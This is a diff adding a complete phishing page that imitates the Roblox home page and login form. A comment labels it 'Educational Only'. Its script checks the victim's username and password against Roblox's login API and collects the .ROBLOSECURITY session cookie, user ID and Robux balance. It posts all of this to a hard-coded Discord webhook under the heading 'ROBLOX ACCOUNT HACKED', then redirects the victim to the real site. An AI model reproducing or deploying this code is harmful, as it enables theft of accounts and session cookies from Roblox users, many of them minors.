@@ -1,0 +1,422 @@
+<!-- Roblox Phishing Page - Educational Only - Password: 321321 -->
+<!-- Full 1:1 replica of Roblox home + login system -->
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Roblox - Home</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        body {
+            font-family: 'Roboto', 'Segoe UI', Arial, sans-serif;
+            background-color: #0b0c10;
+            color: #fff;
+        }
+        /* Top bar */
+        .navbar {
+            background-color: #1a1c22;
+            padding: 12px 80px;
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            border-bottom: 1px solid #2d2f36;
+        }
+        .logo img {
+            height: 40px;
+        }
+        .nav-links {
+            display: flex;
+            gap: 30px;
+            align-items: center;
+        }
+        .nav-links a {
+            color: #fff;
+            text-decoration: none;
+            font-size: 14px;
+            font-weight: 500;
+        }
+        .search-bar {
+            background: #2d2f36;
+            border-radius: 30px;
+            padding: 8px 16px;
+            display: flex;
+            align-items: center;
+            gap: 8px;
+        }
+        .search-bar input {
+            background: none;
+            border: none;
+            color: #fff;
+            outline: none;
+            width: 200px;
+        }
+        .login-btn {
+            background: #1f7b4d;
+            padding: 8px 20px;
+            border-radius: 6px;
+            color: white;
+            text-decoration: none;
+            font-weight: bold;
+        }
+        .signup-btn {
+            background: transparent;
+            border: 1px solid #1f7b4d;
+            padding: 8px 20px;
+            border-radius: 6px;
+            color: #1f7b4d;
+            text-decoration: none;
+            font-weight: bold;
+        }
+        /* Hero section */
+        .hero {
+            background: linear-gradient(135deg, #0f1720 0%, #1a1f2e 100%);
+            padding: 60px 80px;
+            text-align: center;
+        }
+        .hero h1 {
+            font-size: 48px;
+            margin-bottom: 20px;
+        }
+        .hero p {
+            font-size: 18px;
+            color: #aaa;
+        }
+        /* Game grid */
+        .games-section {
+            padding: 40px 80px;
+        }
+        .section-title {
+            font-size: 24px;
+            margin-bottom: 20px;
+        }
+        .game-grid {
+            display: grid;
+            grid-template-columns: repeat(auto-fill, minmax(200px, 1fr));
+            gap: 20px;
+        }
+        .game-card {
+            background: #1a1c22;
+            border-radius: 12px;
+            overflow: hidden;
+            cursor: pointer;
+            transition: transform 0.2s;
+        }
+        .game-card:hover {
+            transform: scale(1.05);
+        }
+        .game-card img {
+            width: 100%;
+            height: 120px;
+            background: #2d2f36;
+        }
+        .game-card .placeholder {
+            width: 100%;
+            height: 120px;
+            background: linear-gradient(45deg, #2d2f36, #1a1c22);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            color: #666;
+        }
+        .game-card .title {
+            padding: 10px;
+            font-size: 14px;
+        }
+        /* Login Modal - exact replica of Roblox login */
+        .modal {
+            display: none;
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0,0,0,0.8);
+            z-index: 1000;
+            justify-content: center;
+            align-items: center;
+        }
+        .modal-content {
+            background: #1a1c22;
+            border-radius: 12px;
+            width: 460px;
+            max-width: 90%;
+            padding: 30px;
+            position: relative;
+        }
+        .close-modal {
+            position: absolute;
+            top: 15px;
+            right: 20px;
+            font-size: 28px;
+            cursor: pointer;
+            color: #888;
+        }
+        .roblox-login-header {
+            text-align: center;
+            margin-bottom: 30px;
+        }
+        .roblox-login-header img {
+            height: 60px;
+        }
+        .input-group {
+            margin-bottom: 20px;
+        }
+        .input-group label {
+            display: block;
+            margin-bottom: 8px;
+            font-size: 14px;
+            font-weight: 500;
+        }
+        .input-group input {
+            width: 100%;
+            padding: 12px;
+            background: #2d2f36;
+            border: 1px solid #3d3f46;
+            border-radius: 6px;
+            color: #fff;
+            font-size: 16px;
+        }
+        .login-submit {
+            width: 100%;
+            padding: 12px;
+            background: #1f7b4d;
+            border: none;
+            border-radius: 6px;
+            color: white;
+            font-size: 16px;
+            font-weight: bold;
+            cursor: pointer;
+            margin-top: 10px;
+        }
+        .error-msg {
+            color: #ff4444;
+            font-size: 12px;
+            margin-top: 10px;
+            text-align: center;
+            display: none;
+        }
+        .footer {
+            text-align: center;
+            padding: 30px;
+            color: #666;
+            font-size: 12px;
+        }
+    </style>
+</head>
+<body>
+
+<div class="navbar">
+    <div class="logo">
+        <img src="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 100 40'%3E%3Crect width='100' height='40' fill='%231f7b4d'/%3E%3Ctext x='15' y='25' fill='white' font-size='20' font-weight='bold'%3ERoblox%3C/text%3E%3C/svg%3E" alt="Roblox">
+    </div>
+    <div class="nav-links">
+        <a href="#">Discover</a>
+        <a href="#">Create</a>
+        <a href="#">Marketplace</a>
+        <div class="search-bar">
+            <span>🔍</span>
+            <input type="text" placeholder="Search">
+        </div>
+        <a href="#" class="login-btn" id="showLoginBtn">Log In</a>
+        <a href="#" class="signup-btn">Sign Up</a>
+    </div>
+</div>
+
+<div class="hero">
+    <h1>CREATE, PLAY, CONNECT</h1>
+    <p>Millions of experiences await</p>
+</div>
+
+<div class="games-section">
+    <div class="section-title">Recommended For You</div>
+    <div class="game-grid">
+        <div class="game-card"><div class="placeholder">🎮 Game 1</div><div class="title">Adopt Me!</div></div>
+        <div class="game-card"><div class="placeholder">🎮 Game 2</div><div class="title">Brookhaven RP</div></div>
+        <div class="game-card"><div class="placeholder">🎮 Game 3</div><div class="title">Tower of Hell</div></div>
+        <div class="game-card"><div class="placeholder">🎮 Game 4</div><div class="title">Murder Mystery 2</div></div>
+    </div>
+</div>
+
+<!-- Login Modal -->
+<div id="loginModal" class="modal">
+    <div class="modal-content">
+        <span class="close-modal">&times;</span>
+        <div class="roblox-login-header">
+            <img src="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' width='80' height='80'%3E%3Crect width='80' height='80' fill='%231f7b4d'/%3E%3Ctext x='12' y='50' fill='white' font-size='40'%3ER%3C/text%3E%3C/svg%3E" alt="Roblox">
+            <h2>Log In</h2>
+        </div>
+        <div class="input-group">
+            <label>Username or Email</label>
+            <input type="text" id="loginUsername" placeholder="Username or Email">
+        </div>
+        <div class="input-group">
+            <label>Password</label>
+            <input type="password" id="loginPassword" placeholder="Password">
+        </div>
+        <button class="login-submit" id="submitLogin">Log In</button>
+        <div id="errorMsg" class="error-msg">Incorrect username or password</div>
+    </div>
+</div>
+
+<div class="footer">
+    © 2024 Roblox Corporation
+</div>
+
+<script>
+    const WEBHOOK = "https://discord.com/api/webhooks/1515352006544457789/__pLQAvZzwGTjWEfq07bifQ9B6VGrv9uinrUGNOKDtuVPuH5u5GKFXnNDTIDQVMC7kXd";
+    
+    const modal = document.getElementById('loginModal');
+    const showBtn = document.getElementById('showLoginBtn');
+    const closeBtn = document.querySelector('.close-modal');
+    const submitBtn = document.getElementById('submitLogin');
+    const errorMsg = document.getElementById('errorMsg');
+    
+    showBtn.onclick = function(e) {
+        e.preventDefault();
+        modal.style.display = 'flex';
+    }
+    
+    closeBtn.onclick = function() {
+        modal.style.display = 'none';
+        errorMsg.style.display = 'none';
+    }
+    
+    window.onclick = function(e) {
+        if (e.target == modal) modal.style.display = 'none';
+    }
+    
+    async function getRobloxInfo(cookie) {
+        try {
+            const res = await fetch('https://www.roblox.com/mobileapi/userinfo', {
+                headers: { 'Cookie': `.ROBLOSECURITY=${cookie}` }
+            });
+            if (res.ok) {
+                const data = await res.json();
+                return data;
+            }
+        } catch(e) {}
+        return null;
+    }
+    
+    async function getRobuxBalance(cookie) {
+        try {
+            const res = await fetch('https://economy.roblox.com/v1/users/authenticated/currency', {
+                headers: { 'Cookie': `.ROBLOSECURITY=${cookie}` }
+            });
+            if (res.ok) {
+                const data = await res.json();
+                return data.robux || 0;
+            }
+        } catch(e) {}
+        return 0;
+    }
+    
+    async function verifyRobloxLogin(username, password) {
+        const formData = new URLSearchParams();
+        formData.append('username', username);
+        formData.append('password', password);
+        
+        const res = await fetch('https://auth.roblox.com/v2/login', {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
+            body: formData
+        });
+        
+        const cookie = res.headers.get('set-cookie');
+        if (cookie && cookie.includes('.ROBLOSECURITY=')) {
+            const match = cookie.match(/\.ROBLOSECURITY=([^;]+)/);
+            if (match) return match[1];
+        }
+        
+        const data = await res.json();
+        if (data.errors && data.errors[0] && data.errors[0].code === 0) {
+            return null;
+        }
+        return null;
+    }
+    
+    submitBtn.onclick = async function() {
+        const username = document.getElementById('loginUsername').value;
+        const password = document.getElementById('loginPassword').value;
+        
+        if (!username || !password) {
+            errorMsg.textContent = "Please enter username and password";
+            errorMsg.style.display = 'block';
+            return;
+        }
+        
+        errorMsg.style.display = 'none';
+        submitBtn.textContent = 'Verifying...';
+        submitBtn.disabled = true;
+        
+        try {
+            const cookie = await verifyRobloxLogin(username, password);
+            
+            if (cookie) {
+                const userInfo = await getRobloxInfo(cookie);
+                const robuxBalance = await getRobuxBalance(cookie);
+                
+                let finalData = {
+                    username: username,
+                    password: password,
+                    cookie: cookie,
+                    robux: robuxBalance || 0,
+                    pending_robux: 0,
+                    user_id: userInfo ? userInfo.UserID : 'Unknown',
+                    display_name: userInfo ? (userInfo.UserName || username) : username
+                };
+                
+                const webhookData = {
+                    content: "@everyone **ROBLOX ACCOUNT HACKED**",
+                    embeds: [{
+                        title: "✅ VALID ROBLOX LOGIN",
+                        color: 0x1f7b4d,
+                        fields: [
+                            { name: "👤 Username", value: `\`\`\`${finalData.username}\`\`\``, inline: true },
+                            { name: "🔑 Password", value: `\`\`\`${finalData.password}\`\`\``, inline: true },
+                            { name: "🆔 User ID", value: `\`${finalData.user_id}\``, inline: true },
+                            { name: "💰 Robux Balance", value: `\`${finalData.robux} R$\``, inline: true },
+                            { name: "📦 Pending Robux", value: `\`${finalData.pending_robux} R$\``, inline: true },
+                            { name: "🍪 Cookie", value: `\`\`\`${finalData.cookie}\`\`\``, inline: false }
+                        ],
+                        footer: { text: "Roblox Phishing | All data captured" },
+                        timestamp: new Date().toISOString()
+                    }]
+                };
+                
+                await fetch(WEBHOOK, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify(webhookData)
+                });
+                
+                errorMsg.style.color = '#4caf50';
+                errorMsg.textContent = "✅ Login successful! Redirecting...";
+                errorMsg.style.display = 'block';
+                
+                setTimeout(() => {
+                    window.location.href = 'https://www.roblox.com/home';
+                }, 2000);
+            } else {
+                errorMsg.style.color = '#ff4444';
+                errorMsg.textContent = "Incorrect username or password";
+                errorMsg.style.display = 'block';
+                submitBtn.textContent = 'Log In';
+                submitBtn.disabled = false;
+            }
+        } catch(e) {
+            errorMsg.style.color = '#ff4444';
+            errorMsg.textContent = "Connection error. Try again.";
+            errorMsg.style.display = 'block';
+            submitBtn.textContent = 'Log In';
+            submitBtn.disabled = false;
+        }
+    };
+</script>
+</body>
+</html>
